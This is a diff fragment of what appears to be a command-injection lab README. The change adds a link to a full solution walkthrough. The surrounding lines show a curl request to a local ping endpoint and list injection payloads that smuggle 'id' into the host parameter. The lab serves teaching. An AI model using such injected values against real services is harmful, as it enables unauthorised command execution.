@@ -30,6 +30,8 @@ curl -s "localhost:19072/ping?host=127.0.0.1;id"      # URL-encode ; as %3B if y
 </details>
 
 ## Solution
+**Full walkthrough: [SOLUTION.md](SOLUTION.md)**
+
 <details><summary>Show the solution</summary>
 
 Payloads: `127.0.0.1; id`, `x || id`, `127.0.0.1 | id`, `127.0.0.1%0aid`.
